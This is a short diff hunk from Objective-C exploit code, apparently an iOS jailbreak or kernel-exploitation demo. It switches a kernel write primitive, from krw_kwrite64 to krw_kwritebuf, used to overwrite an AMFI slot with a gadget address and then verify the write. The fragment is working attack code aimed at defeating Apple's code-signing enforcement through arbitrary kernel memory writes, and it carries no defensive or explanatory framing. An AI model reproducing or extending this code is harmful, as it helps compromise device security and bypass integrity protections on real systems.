@@ -162,7 +162,7 @@ void RemoteCallRun(void (^phase)(DemoPhase))
                  amfiSlot, amfiGadget, amfiRead, amfiOrig]);
         if (amfiRead == KRWStatusOK) {
             uint64_t amfiNew = (amfiOrig & 0xffffffff00000000ULL) | (amfiGadget & 0xffffffffULL);
-            int amfiWrite = krw_kwrite64(amfiSlot, amfiNew);
+            int amfiWrite = krw_kwritebuf(amfiSlot, &amfiNew, sizeof(amfiNew));
             uint64_t amfiCheck = 0;
             krw_kreadbuf(amfiSlot, &amfiCheck, sizeof(amfiCheck));
             DemoLog([NSString stringWithFormat:@"AMFI write=%d new=%#llx check=%#llx ok=%d",
